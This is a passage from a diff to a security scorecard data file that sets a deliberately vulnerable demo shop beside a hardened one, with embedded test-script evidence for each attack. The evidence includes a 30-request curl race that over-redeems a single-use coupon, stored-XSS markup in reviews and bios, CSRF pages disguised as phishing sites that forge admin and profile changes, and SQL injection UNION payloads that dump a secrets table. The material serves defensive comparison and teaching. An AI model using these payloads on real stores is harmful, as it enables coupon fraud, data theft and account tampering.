+              "caption": "4. The repeated/concurrent flood then trips the per-user coupon rate limit — the tail is rejected with \"Too many requests\"."
             }
           ],
           "uiView": true
@@ -1870,10 +1964,10 @@
       ],
       "controlSnippet": {
         "shown": true,
-        "code": "/**\n * Coupon preview for checkout. The discount is applied to the SERVER cart\n * total; the client never supplies a total. Does not consume the coupon.\n * A mutation so every guess is counted: a bad code is returned, not thrown,\n * because a throw would roll back the rate-limit increment.\n */\nexport const previewCoupon = mutation({\n  args: { code: v.string() },\n  handler: async (ctx, { code }) => {\n    const user = await requireUser(ctx);\n    // Rate-limit coupon guesses per user; checkout (create) consumes the coupon\n    // in one serializable transaction, so a single-use code cannot be raced.\n    await enforceRateLimit(ctx, `coupon:${user._id}`, COUPON_ATTEMPTS, COUPON_WINDOW_MS);\n    const coupon = await usableCoupon(ctx, code);\n    // One uniform error for unknown / expired / used-up codes: no validity oracle.\n    if (!coupon) return { ok: false as const, error: COUPON_ERROR };",
+        "code": "    // Validate AND consume the single-use coupon in this one serializable\n    // mutation: the uses-left check and the usedCount increment cannot be split,\n    // so racing checkouts can never redeem a one-time code twice. Per-user coupon\n    // attempts are rate limited (shared with preview) so the code cannot be flooded.\n    if (couponCode && couponCode.trim()) {\n      await enforceRateLimit(ctx, `coupon:${user._id}`, COUPON_ATTEMPTS, COUPON_WINDOW_MS);\n      const coupon = await usableCoupon(ctx, couponCode);\n      // Returned, not thrown, so the guess above stays counted; no order is placed.\n      if (!coupon) return { ok: false as const, error: COUPON_ERROR };\n      await ctx.db.patch(coupon._id, { usedCount: coupon.usedCount + 1 });\n      discount = roundMoney(subtotal * coupon.discount);\n      appliedCode = coupon.code;\n    }",
         "file": "convex/orders.ts",
-        "lineStart": 52,
-        "lineEnd": 67,
+        "lineStart": 113,
+        "lineEnd": 125,
         "lang": "ts",
         "note": null
       },
@@ -1890,11 +1984,11 @@
         {
           "kind": "evidence",
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
-          "code": "ROWS[14] = async (H) => {\n  await H.oss(\"oss-legit\", \"owner\", { role: \"Buyer applies the coupon once\", verdict: \"succeeds\", note: \"A normal checkout applies the single-use coupon one time; the cart total drops by the discount.\", method: \"POST\", path: \"/api/coupon/apply\", contentType: JSON_CT, body: { code: \"FLASHSALE\", cartTotal: 100 }, ui: { steps: [\n    { goto: \"/checkout\", wait: 1600, caption: \"1. The checkout page has a coupon field; FLASHSALE is a single-use code.\" },\n    { request: true, caption: \"2. Applying it once returns the discounted total — the intended behaviour.\" },\n  ] } });\n  await H.oss(\"oss-attack\", \"owner\", { role: \"Replay a single-use coupon\", verdict: \"ALSO succeeds — accepted (non-atomic)\", note: \"The coupon check and the usage increment are separate steps, so racing checkouts all pass the check and over-redeem a single-use code.\", method: \"POST\", path: \"/api/coupon/apply\", contentType: JSON_CT, body: { code: \"FLASHSALE\", cartTotal: 100 }, ui: { steps: [\n    { act: panelAct(\"DevTools — Network\", \"The coupon applies in two non-atomic steps: check 'is it unused?' then later increment the usage counter\", [ { label: \"POST /api/coupon/apply\", text: '{ \"code\": \"FLASHSALE\", \"cartTotal\": 100 }', color: \"#67e8f9\" }, { label: \"Note\", text: \"The validity check and the usage increment are separate round-trips, leaving a race window between them.\" } ]), caption: \"1. The apply handler checks validity and increments usage as two separate steps — a race window.\" },\n    { act: termAct(\"2. Fire 30 checkouts into that window at once; every one passes the 'unused?' check before any increment lands.\",\n        \"seq 30 | xargs -P30 -I{} curl -s -X POST $OOPSSEC/api/coupon/apply \\\\\\n  -H 'content-type: application/json' --cookie \\\"$SESSION\\\" \\\\\\n  --data '{\\\"code\\\":\\\"FLASHSALE\\\",\\\"cartTotal\\\":100}' | grep -c '\\\"applied\\\":true'\",\n        \"30            # all 30 concurrent requests accepted the single-use code\\ndiscount granted x30  (should be x1)\"),\n      wait: 400, caption: \"2. Thirty concurrent applies all pass the single-use check — the code is redeemed 30×.\" },\n    { request: true, caption: \"3. A single apply call, shown as the DevTools view: the response accepts the code (flag masked); under the race all 30 do.\" },\n  ] } });\n  await H.cx(\"rs-legit\", \"mallory\", { role: \"Buyer previews a coupon\", verdict: \"allowed — server validates\", note: \"previewCoupon/create (convex/orders.ts:57/93) validate and consume the coupon in one serializable transaction; the discount applies to the server total.\", kind: \"mutation\", path: \"orders:previewCoupon\", args: { code: \"FLASHSALE\" } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Buyer guesses coupons repeatedly\", verdict: 'refused — \"Invalid or expired coupon code\" + rate limit', note: \"Unknown/expired/used-up codes get one uniform error (no oracle); guesses are rate-limited (10/10min). A single-use code cannot be double-spent because the check-and-consume is atomic.\", kind: \"mutation\", path: \"orders:previewCoupon\", args: { code: \"NOT-A-REAL-CODE\" } });\n};",
+          "code": "ROWS[14] = async (H) => {\n  // Seed each demo buyer's cart with one item so the /checkout coupon field is\n  // actually on screen when the page renders (both stores hide it on an empty cart).\n  if (!RS_ONLY) {\n    const ossSeed = await ossFirstProduct(H, \"owner\");\n    if (ossSeed) await H._oss(\"owner\", { method: \"POST\", path: \"/api/cart/add\", headers: { \"content-type\": JSON_CT }, body: JSON.stringify({ productId: ossSeed.id, quantity: 1 }) });\n  }\n  const rsSeed = await rsFirstProductId(H);\n  if (rsSeed) await H._cx(\"mallory\", { kind: \"mutation\", path: \"cart:add\", args: { productId: rsSeed, quantity: 1 } });\n\n  // Positive controls first (neither consumes the coupon).\n  await H.oss(\"oss-legit\", \"owner\", { role: \"Buyer applies the coupon once\", verdict: \"succeeds\", note: \"A normal checkout applies the single-use coupon one time; the cart total drops by the discount.\", method: \"POST\", path: \"/api/coupon/apply\", contentType: JSON_CT, body: { code: COUPON, cartTotal: 100 }, ui: { steps: [\n    { goto: \"/checkout\", wait: 1600, caption: \"1. The checkout page has a coupon field; FLASHSALE is a single-use code.\" },\n    { request: true, caption: \"2. Applying it once returns the discounted total — the intended behaviour.\" },\n  ] } });\n  await H.cx(\"rs-legit\", \"mallory\", { role: \"Buyer previews a coupon\", verdict: \"allowed — server validates\", note: \"previewCoupon/create (convex/orders.ts) validate and consume the coupon in one serializable transaction; the discount applies to the server total.\", kind: \"mutation\", path: \"orders:previewCoupon\", args: { code: COUPON }, ui: { url: \"/checkout\", wait: 1600 } });\n\n  // -------- OopsSec: N racers, each own cart, all fire POST /api/orders at once.\n  if (!RS_ONLY) {\n    ossCouponReset();\n    const ossRacers = [];\n    for (let i = 0; i < RACERS; i++) ossRacers.push(await ossRacerPage(`parity.race${String.fromCharCode(97 + i)}@example.com`));\n    const prodRaw = await inpageFetch(ossRacers[0].page, { url: `${OSS}/api/products`, method: \"GET\", limit: 200000 });\n    const l0 = JSON.parse(prodRaw.body || \"{}\");\n    const ossProd = (Array.isArray(l0) ? l0 : l0.products || [])[0];\n    for (const r of ossRacers)\n      await inpageFetch(r.page, { url: `${OSS}/api/cart/add`, method: \"POST\", headers: { \"content-type\": JSON_CT }, body: JSON.stringify({ productId: ossProd.id, quantity: 1 }) });\n    const ossDiscounted = Math.round(ossProd.price * 0.5 * 100) / 100;\n    const ossBefore = ossCouponUsed();\n    const ossTally = await concurrentRedeem(\n      ossRacers.length,\n      async (i) => {\n        const raw = await inpageFetch(ossRacers[i].page, { url: `${OSS}/api/orders`, method: \"POST\", headers: { \"content-type\": JSON_CT }, body: JSON.stringify({ total: ossDiscounted, couponCode: COUPON }), limit: 200000 });\n        try { const o = JSON.parse(raw.body || \"{}\"); if (o.id) return { redeemed: true }; if (o.error) return { error: o.error }; } catch {}\n        return { error: `HTTP ${raw.status}` };\n      },\n      classifyOss,\n    );\n    const ossAfter = ossCouponUsed();\n    for (const r of ossRacers) await r.ctx.close();\n\n    await H.ossPage(\"oss-attack\", \"owner\", { role: `${RACERS} racers redeem the single-use code at once`, verdict: \"ALSO succeeds — code over-redeemed\", note: \"OopsSec checks usedCount < maxUses, waits, then increments — two non-atomic steps. Every racer passes the check before any increment lands, so the one single-use coupon is applied many times.\", url: \"/checkout\", steps: [\n      { goto: \"/checkout\", wait: 1400, caption: \"1. The same single-use FLASHSALE coupon, redeemed by a concurrent burst instead of once.\" },\n      { act: raceSourcePanel(), caption: \"2. The burst script fires every redeem simultaneously (true concurrency), then tallies the outcomes.\" },\n      { act: panelAct(\"Results — OopsSec (localhost:3211 reference)\", `${RACERS} racers, one single-use coupon, fired at once`, [\n        { label: \"tally\", text: tallyLine(ossTally), color: \"#fca5a5\" },\n        { label: \"coupon FLASHSALE usedCount (DB)\", text: `${ossBefore}  →  ${ossAfter}   (maxUses is 1 — the one-time code was applied ${ossAfter}×)`, color: \"#fca5a5\" },\n      ]), caption: `3. The race wins: every one of the ${RACERS} concurrent redeems is accepted, so the single-use code is applied ${ossAfter}× (should be 1).` },\n    ] });\n  }\n\n  // -------- RealSec: N racers, each own cart, all fire orders.create at once;\n  // then one user fires a repeated burst to show the per-user rate limit.\n  const rsProd = await rsFirstProductId(H);\n  const rsRacers = [];\n  for (let i = 0; i < RACERS; i++) rsRacers.push(await rsRacerPage(`parity.race${String.fromCharCode(97 + i)}@example.com`, `Race${i}`));\n  for (const r of rsRacers) await convexFetch(r.page, { kind: \"mutation\", path: \"cart:add\", args: { productId: rsProd, quantity: 1 }, auth: true, limit: 200000 });\n  const rsRaceTally = await concurrentRedeem(\n    rsRacers.length,\n    async (i) => parseConvexValue(await convexFetch(rsRacers[i].page, { kind: \"mutation\", path: \"orders:create\", args: { couponCode: COUPON }, auth: true, limit: 200000 })),\n    classifyRs,\n  );\n  for (const r of rsRacers) await r.ctx.close();\n\n  // Fresh identity each run so the per-user coupon window starts empty — the\n  // burst then deterministically shows the first COUPON_ATTEMPTS land before the\n  // tail is rate-limited, rather than a budget already spent by an earlier run.\n  const rl = await rsRacerPage(`parity.racerl${Date.now().toString(36)}@example.com`, \"RateLimit\");\n  const rsRateTally = await concurrentRedeem(\n    RATELIMIT_BURST,\n    async () => parseConvexValue(await convexFetch(rl.page, { kind: \"mutation\", path: \"orders:previewCoupon\", args: { code: COUPON }, auth: true, limit: 200000 })),\n    classifyRs,\n  );\n  await rl.ctx.close();\n\n  await H.rsPage(\"rs-attack\", \"mallory\", { role: `${RACERS} racers redeem at once, then a repeated burst`, verdict: \"refused — one redemption, then rate-limited\", note: \"orders.create validates AND consumes the coupon in one Convex mutation, so exactly one racer wins and the rest see it used up (generic error, no oracle). Repeated attempts then trip the per-user coupon rate limit (10/10min).\", url: \"/checkout\", steps: [\n    { goto: \"/checkout\", wait: 1600, caption: \"1. RealSec's checkout coupon field — the same single-use FLASHSALE code, attacked by the same concurrent burst.\" },\n    { act: raceSourcePanel(), caption: \"2. The identical burst script, run against RealSec's Convex API.\" },\n    { act: panelAct(\"Results — RealSec (atomic check-and-consume)\", `${RACERS} racers, one single-use coupon, fired at once`, [\n      { label: \"tally\", text: tallyLine(rsRaceTally), color: \"#86efac\" },\n      { label: \"outcome\", text: `exactly one redemption; the other ${RACERS - 1} re-run and see the coupon used up — \"Invalid or expired coupon code\" (no validity oracle). usedCount can never pass 1.`, color: \"#86efac\" },\n    ]), caption: `3. The race loses: exactly 1 of ${RACERS} concurrent redeems wins; the rest are refused as already-redeemed.` },\n    { act: panelAct(\"Results — RealSec (per-user rate limit)\", `${RATELIMIT_BURST} repeated redeem attempts from one user`, [\n      { label: \"tally\", text: tallyLine(rsRateTally), color: \"#86efac\" },\n      { label: \"control\", text: \"10 coupon attempts per user per 10 minutes (shared by preview and checkout); the tail is thrown back with \\\"Too many requests\\\".\", color: \"#86efac\" },\n    ]), caption: \"4. The repeated/concurrent flood then trips the per-user coupon rate limit — the tail is rejected with \\\"Too many requests\\\".\" },\n  ] });\n};",
           "lang": "js",
-          "lineStart": 1093,
-          "lineEnd": 1108,
-          "redacted": true
+          "lineStart": 1207,
+          "lineEnd": 1294,
+          "redacted": false
         }
       ],
       "notPresent": null,
@@ -1903,11 +1997,11 @@
         "events": [],
         "shot": null,
         "oss": "OopsSec records no security event for this — it ships no security-event store.",
-        "note": "The payload is rejected by the Convex argument validator before the handler runs, or accepted and matched / stored as inert data. There is no exploit and no handler hook that would record a security event.",
+        "note": "RealSec refuses this inside a Convex mutation that throws a ConvexError, which rolls the transaction back; a log written inside that mutation would roll back with it. No event is emitted.",
         "gap": {
-          "reason": "The payload is rejected by the Convex argument validator before the handler runs, or accepted and matched / stored as inert data. There is no exploit and no handler hook that would record a security event.",
-          "recommendation": "Low value — these outcomes are indistinguishable from an honest typo or a no-op; logging them would be noise.",
-          "worth": false
+          "reason": "RealSec refuses this inside a Convex mutation that throws a ConvexError, which rolls the transaction back; a log written inside that mutation would roll back with it. No event is emitted.",
+          "recommendation": "Worth logging — the rate-limit / brute-force trips especially — but it must be emitted after the rollback (a scheduled logger or the HTTP-layer middleware), not inside the mutation.",
+          "worth": true
         }
       }
     },
@@ -2032,8 +2126,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[15] = async (H) => {\n  const p = await ossFirstProduct(H, \"owner\");\n  const ossProdUrl = p ? `/products/${p.id}` : \"/\";\n  await H.oss(\"oss-legit\", \"owner\", { role: \"Shopper posts a plain review\", verdict: \"succeeds\", note: \"A normal text review is stored and shown.\", method: \"POST\", path: p ? `/api/products/${p.id}/reviews` : \"/api/products\", contentType: JSON_CT, body: { content: \"Great cheese board!\" }, ui: { url: ossProdUrl, wait: 1800 } });\n  await H.oss(\"oss-attack\", \"owner\", { role: \"Stored review carrying injected HTML\", verdict: \"ALSO succeeds — stored XSS renders\", note: \"The review is stored raw and injected via innerHTML, so the markup renders live for every visitor (here a visible injected box).\", method: \"POST\", path: p ? `/api/products/${p.id}/reviews` : \"/api/products\", contentType: JSON_CT, body: { content: XSS_PAYLOAD }, ui: { url: ossProdUrl, wait: 1800 } });\n  const pid = await rsFirstProductId(H);\n  const rsProdUrl = pid ? `/products/${pid}` : \"/\";\n  await H.cx(\"rs-legit\", \"mallory\", { role: \"Reviewer (mallory)\", verdict: \"allowed — positive control\", note: \"reviews.create (convex/reviews.ts:34) stores content as text and sets the author server-side; a normal review shows.\", kind: \"mutation\", path: \"reviews:create\", args: { productId: pid, content: \"Great cheese board!\" }, ui: { url: rsProdUrl, wait: 1800 } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Reviewer injects the same HTML\", verdict: \"neutralized — rendered as inert text\", note: \"reviews.create stores the content and sets the author server-side; the product page renders {review.content} as text, so the identical payload shows as literal characters and never executes.\", kind: \"mutation\", path: \"reviews:create\", args: { productId: pid, content: XSS_PAYLOAD }, ui: { url: rsProdUrl, wait: 1800 } });\n};",
           "lang": "js",
-          "lineStart": 1111,
-          "lineEnd": 1120,
+          "lineStart": 1297,
+          "lineEnd": 1306,
           "redacted": false
         }
       ],
@@ -2148,8 +2242,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[16] = async (H) => {\n  await H._oss(\"owner\", { method: \"POST\", path: \"/api/user/profile\", headers: { \"content-type\": \"application/json\", referer: `${OSS}/profile` }, body: JSON.stringify({ displayName: \"Scorecard Demo\", bio: \"Cheese enthusiast since 2019.\" }) });\n  await H.ossPage(\"oss-legit\", \"owner\", { role: \"User saves a plain-text bio\", verdict: \"succeeds\", note: \"A normal text bio is saved via POST /api/user/profile and shown on the profile.\", steps: [\n    { goto: \"/profile\", wait: 1600, caption: \"1. /profile hosts an editable Bio field; a plain-text bio saves and renders back as text — the intended feature.\" },\n  ] });\n  await H._oss(\"owner\", { method: \"POST\", path: \"/api/user/profile\", headers: { \"content-type\": \"application/json\", referer: `${OSS}/profile` }, body: JSON.stringify({ displayName: \"Scorecard Demo\", bio: XSS_PAYLOAD }) });\n  await H.ossPage(\"oss-attack\", \"owner\", { role: \"User saves HTML in their bio, then views it\", verdict: \"ALSO succeeds — bio HTML executes\", note: \"The bio is stored raw and injected as HTML, so markup in the bio renders live for anyone who views the profile.\", steps: [\n    { act: panelAct(\"Burp — Proxy › Repeater\", \"Save a bio that is HTML markup instead of plain text\", [ { label: \"POST /api/user/profile\", text: '{ \"bio\": \"<div style=\\\\\"background:#dc2626;color:#fff\\\\\">XSS-INJECTED-HTML</div>\" }', color: \"#fca5a5\" }, { label: \"Note\", text: \"The bio field accepts raw markup; nothing strips or encodes it on the way in (an onerror image payload would work the same).\" } ]), caption: \"1. Save a bio containing HTML, not text — the field takes raw markup.\" },\n    { goto: \"/profile\", wait: 1600, caption: \"2. Viewing the profile injects the bio as live HTML — the injected block renders; a script/onerror payload would execute the same way.\" },\n  ] });\n  await H._cx(\"alice\", { kind: \"mutation\", path: \"profile:update\", args: { bio: XSS_PAYLOAD } });\n  await H.rsPage(\"rs-attack\", \"alice\", { role: \"User saves the same HTML, then views it\", verdict: \"refused — shown as plain text\", note: \"profile.update (convex/profile.ts:30) stores the bio; the profile page renders {profile.bio} as text, so the markup is inert (and >500 chars is rejected).\", steps: [\n    { act: panelAct(\"Convex mutation — profile.update\", \"Save the identical HTML payload as the bio\", [ { label: \"args\", text: '{ \"bio\": \"<div style=\\\\\"background:#dc2626;color:#fff\\\\\">XSS-INJECTED-HTML</div>\" }', color: \"#67e8f9\" }, { label: \"Note\", text: \"Accepted as a plain string value (max 500 chars) and stored verbatim.\" } ]), caption: \"1. RealSec accepts the same payload as a bio string — stored verbatim.\" },\n    { goto: \"/profile\", wait: 1800, caption: \"2. The profile renders {profile.bio} as React text, so the markup shows as literal characters and never executes.\" },\n  ] });\n};",
           "lang": "js",
-          "lineStart": 1123,
-          "lineEnd": 1138,
+          "lineStart": 1309,
+          "lineEnd": 1324,
           "redacted": false
         }
       ],
@@ -2159,9 +2253,9 @@
         "events": [],
         "shot": null,
         "oss": "OopsSec records no security event for this — it ships no security-event store.",
-        "note": "The control acts in-flow without rejecting a request (the redirect target is sanitised to same-origin, or the input is rendered as inert text), so there is no server-side security event.",
+        "note": "The control acts in-flow without rejecting a request (an unauthorized redirect target falls back to the default page, or the input is rendered as inert text), so there is no server-side security event.",
         "gap": {
-          "reason": "The control acts in-flow without rejecting a request (the redirect target is sanitised to same-origin, or the input is rendered as inert text), so there is no server-side security event.",
+          "reason": "The control acts in-flow without rejecting a request (an unauthorized redirect target falls back to the default page, or the input is rendered as inert text), so there is no server-side security event.",
           "recommendation": "Low value — nothing is blocked server-side; the attack simply has no effect.",
           "worth": false
         }
@@ -2288,8 +2382,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[17] = async (H) => {\n  await H.ossPage(\"oss-legit\", \"admin\", { role: \"Admin changes an order status from the dashboard\", verdict: \"succeeds\", note: \"The intended flow: an admin updates ORD-003's status from the admin orders table (a same-site action from /admin).\", steps: [\n    { goto: \"/admin\", wait: 2000, maxHeight: 1500, caption: \"1. The admin dashboard lists orders (ORD-003 among them); each has a status control — the legitimate way to change an order.\" },\n  ] });\n  await H.ossPage(\"oss-attack\", \"admin\", { role: \"Admin tricked into opening a hidden page\", verdict: \"ALSO succeeds — forged admin order change\", note: \"A page the admin was lured to open auto-fires a cross-site POST that changes an order with the admin's cookie and no CSRF token; the server returns the CSRF flag.\", steps: [\n    { goto: \"/admin\", wait: 2000, maxHeight: 1500, caption: \"1. The admin is logged in; ORD-003 sits in the orders table with status PENDING.\" },\n    { goto: \"/exploits/csrf-attack.html\", wait: 1500, caption: \"2. A phishing link opens what looks like a Proton Mail page — actually an attacker page hosting a hidden auto-submitting form.\" },\n    { act: async (page) => {\n        const r = await inpageFetch(page, { url: `${OSS}/api/orders/ORD-003`, method: \"POST\", headers: { \"content-type\": \"application/json\" }, body: JSON.stringify({ status: \"DELIVERED\" }) });\n        let resp = \"\";\n        try { const j = JSON.parse(r.body || \"{}\"); resp = j.flag ? `flag: ${j.flag}\\n${j.message || \"\"}` : (j.message || r.body || \"\").slice(0, 300); } catch { resp = (r.body || \"\").slice(0, 300); }\n        await renderSectionsHere(page, \"DevTools — Network (request fired by the disguised page)\", \"The hidden page POSTs an admin-only order change with the admin's cookie attached automatically — and no CSRF token\", [\n          { label: \"Request\", text: 'POST /api/orders/ORD-003\\ncookie: <admin session>   (sent automatically, cross-site)\\n(no X-CSRF-Token header)\\n\\n{ \"status\": \"DELIVERED\" }', color: \"#fca5a5\" },\n          { label: `Response ${r.status}`, text: resp, color: \"#86efac\" },\n        ]);\n      }, wait: 500, caption: \"3. The disguised page fires POST /api/orders/ORD-003 with the admin's cookie and no CSRF token — accepted; the server returns the CSRF flag (masked).\" },\n    { goto: \"/admin\", wait: 2000, maxHeight: 1500, caption: \"4. Back on the admin dashboard, ORD-003's status has flipped to DELIVERED — the forged request took effect.\" },\n  ] });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — bearer mutation, admin-only\", note: \"The sensitive state change (orders.updateStatus, convex/orders.ts:264) is a Convex mutation carrying a bearer token — not a cookie — so it cannot be CSRF-forged; admin is allowed. The admin dashboard where these changes are made is shown.\", kind: \"query\", path: \"orders:adminList\", args: {}, ui: { url: \"/admin\", wait: 1800 } });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Cross-site tokenless POST\", verdict: \"refused — 403 (CSRF)\", note: \"The one cookie-auth state-changing route, /api/tracking, is wrapped by withCsrf and rejects a request with no valid CSRF token.\", method: \"POST\", path: \"/api/tracking\", contentType: JSON_CT, body: { path: \"/\" } });\n};",
           "lang": "js",
-          "lineStart": 1141,
-          "lineEnd": 1161,
+          "lineStart": 1327,
+          "lineEnd": 1347,
           "redacted": false
         }
       ],
@@ -2415,8 +2509,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[18] = async (H) => {\n  await H.ossPage(\"oss-attack\", \"owner\", { role: \"Victim opens a hidden page that rewrites their profile\", verdict: \"ALSO succeeds — bio planted + XSS chained\", note: \"A page the victim was lured to open auto-POSTs to /api/user/profile with their cookie (no CSRF token), planting an HTML bio; viewing their own profile then both renders the injected markup and releases the chain flag.\", steps: [\n    { goto: \"/exploits/csrf-profile-takeover.html\", wait: 1500, caption: \"1. A phishing link opens what looks like a LinkedIn endorsement page — actually an attacker page with a hidden auto-submitting form.\" },\n    { act: async (page) => {\n        const body = `displayName=pwned-by-csrf&bio=${encodeURIComponent(XSS_PAYLOAD)}`;\n        const r = await inpageFetch(page, { url: `${OSS}/api/user/profile`, method: \"POST\", headers: { \"content-type\": \"application/x-www-form-urlencoded\" }, body });\n        await renderSectionsHere(page, \"DevTools — Network (request fired by the disguised page)\", \"The hidden form POSTs to the victim's profile with their cookie attached automatically — and no CSRF token\", [\n          { label: \"Request\", text: 'POST /api/user/profile\\ncookie: <victim session>   (sent automatically, cross-site)\\n(no X-CSRF-Token header)\\ncontent-type: application/x-www-form-urlencoded\\n\\ndisplayName=pwned-by-csrf&bio=<div style=\"…\">XSS-INJECTED-HTML</div>', color: \"#fca5a5\" },\n          { label: `Response ${r.status}`, text: (r.body || \"\").slice(0, 200), color: \"#86efac\" },\n        ]);\n      }, wait: 500, caption: \"2. The disguised page fires the cross-site POST with the victim's cookie and no CSRF token — the profile write is accepted and marked csrf-exploited.\" },\n    { goto: \"/profile\", wait: 1800, caption: \"3. The victim later opens their own profile: the planted HTML bio renders live (the injected block), and the server releases the CSRF-chain flag (masked).\" },\n  ] });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice) via bearer\", verdict: \"allowed — positive control\", note: \"profile.update (convex/profile.ts:30) is a Clerk-bearer mutation the owner calls from the app; alice's profile shows the change she made.\", kind: \"mutation\", path: \"profile:update\", args: { displayName: \"Alice\" }, ui: { url: \"/profile\", wait: 1800 } });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Cross-site form POST\", verdict: \"refused — no such route (404)\", note: \"There is no cookie-auth /api/user/profile route; profile writes require a bearer token, so a cookie-only cross-site POST cannot forge one. API-level only: the forged POST hits a route that returns 404 JSON — no HTML surface renders.\", method: \"POST\", path: \"/api/user/profile\", contentType: \"application/x-www-form-urlencoded\", body: \"bio=pwned&displayName=pwned\" });\n};",
           "lang": "js",
-          "lineStart": 1164,
-          "lineEnd": 1179,
+          "lineStart": 1350,
+          "lineEnd": 1365,
           "redacted": false
         }
       ],
@@ -2531,8 +2625,8 @@
         "shown": true,
         "code": "// SQL-injection defence: there is no SQL. `status` is an enum validator, so a\n// UNION/`'` payload is rejected by the validator; results are the caller's own\n// orders, fetched by a typed index, never an interpolated query string.\n/** The caller's orders, optionally filtered by an enum-validated status. */\nexport const listMine = query({\n  args: { status: v.optional(orderStatusValidator) },\n  handler: async (ctx, { status }) => {\n    const user = await requireUserQuery(ctx);\n    const rows = await ctx.db\n      .query(\"orders\")\n      .withIndex(\"byUser\", (q) => q.eq(\"userId\", user._id))\n      .take(500);",
         "file": "convex/orders.ts",
-        "lineStart": 230,
-        "lineEnd": 241,
+        "lineStart": 234,
+        "lineEnd": 245,
         "lang": "ts",
         "note": null
       },
@@ -2551,8 +2645,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[19] = async (H) => {\n  await H.oss(\"oss-legit\", \"owner\", { role: \"Buyer searches their own orders by status\", verdict: \"succeeds\", note: \"The order-search page filters the buyer's own orders by a status value.\", method: \"POST\", path: \"/api/orders/search\", contentType: JSON_CT, body: { status: \"PENDING\" }, ui: { steps: [\n    { goto: \"/orders/search\", wait: 1800, caption: \"1. The Order Search page offers a status filter over the buyer's orders.\" },\n    { request: true, caption: \"2. A normal status (PENDING) returns just the buyer's matching orders — the intended feature.\" },\n  ] } });\n  await H.oss(\"oss-attack\", \"owner\", { role: \"status = UNION SELECT …\", verdict: \"ALSO succeeds — dumps secrets\", note: \"The status filter is concatenated into SQL and a UNION dumps another table.\", method: \"POST\", path: \"/api/orders/search\", contentType: JSON_CT, body: { status: \"' UNION SELECT token,0,'x','x','x','x','x','x','x' FROM internal_secrets WHERE slug='sql-injection'--\" }, ui: { steps: [\n    { act: panelAct(\"DevTools — Network\", \"The status filter goes to POST /api/orders/search in the request body — a value the UI only ever sends from a dropdown\", [ { label: \"POST /api/orders/search\", text: '{ \"status\": \"PENDING\" }', color: \"#67e8f9\" }, { label: \"Probe\", text: \"Send status: \\\"' OR '1'='1\\\" → extra rows come back, so the value is concatenated straight into a SQL WHERE clause.\" } ]), caption: \"1. The status value is sent in the request body and concatenated into SQL — a quote confirms injection.\" },\n    { request: true, caption: \"2. A UNION SELECT over internal_secrets matches the column count and dumps a secret token — the flag (masked).\" },\n  ] } });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice)\", verdict: \"allowed — positive control\", note: \"orders.listMine (convex/orders.ts:215) filters the caller's own orders by an enum-validated status. Alice's own Order Search page is shown.\", kind: \"query\", path: \"orders:listMine\", args: { status: \"PENDING\" }, ui: { url: \"/orders/search\", wait: 1800 } });\n  await H.cx(\"rs-attack\", \"alice\", { role: \"status = SQL payload\", verdict: \"refused — enum validator rejects\", note: \"A non-enum status is rejected by the Convex validator; there is no SQL and no raw query to inject into. API-level only: the status filter is a fixed dropdown in the UI, so the SQL payload cannot be entered through the page.\", kind: \"query\", path: \"orders:listMine\", args: { status: \"' UNION SELECT token FROM internal_secrets--\" } });\n};",
           "lang": "js",
-          "lineStart": 1182,
-          "lineEnd": 1193,
+          "lineStart": 1368,
+          "lineEnd": 1379,
           "redacted": false
         }
       ],
@@ -2691,8 +2785,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[20] = async (H) => {\n  const payload = \"zzqq' UNION SELECT 'inj','INJECTED-ROW','x',0,'' --\";\n  const searchUrl = (q) => `/products/search?q=${encodeURIComponent(q)}`;\n  await H.oss(\"oss-legit\", \"anon\", { role: \"Shopper searches\", verdict: \"succeeds\", note: \"A normal search returns matching products.\", method: \"GET\", path: `/api/products/search?q=${encodeURIComponent(\"cheese\")}`, ui: { url: searchUrl(\"cheese\"), wait: 1800 } });\n  await H.oss(\"oss-attack\", \"anon\", { role: \"q = UNION SELECT …\", verdict: \"ALSO succeeds — returns an injected row\", note: \"The search term is interpolated into a raw LIKE query; a UNION injects a crafted 'INJECTED-ROW' product into the results page.\", method: \"GET\", path: `/api/products/search?q=${encodeURIComponent(payload)}`, ui: { url: searchUrl(payload), wait: 1800 } });\n  await H.cx(\"rs-legit\", \"anon\", { role: \"Shopper searches\", verdict: \"allowed — positive control\", note: \"products.search (convex/products.ts:35) matches the (length-capped) term against public fields in memory; a normal search returns products.\", kind: \"query\", path: \"products:search\", args: { q: \"cheese\" }, ui: { url: searchUrl(\"cheese\"), wait: 1800 } });\n  await H.cx(\"rs-attack\", \"anon\", { role: \"q = UNION SELECT …\", verdict: \"refused — 0 rows, treated as text\", note: \"The payload is matched literally as a product term: no SQL, no injected row, the results page shows nothing found.\", kind: \"query\", path: \"products:search\", args: { q: payload }, ui: { url: searchUrl(payload), wait: 1800 } });\n};",
           "lang": "js",
-          "lineStart": 1196,
-          "lineEnd": 1203,
+          "lineStart": 1382,
+          "lineEnd": 1389,
           "redacted": false
         }
       ],
@@ -2807,8 +2901,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
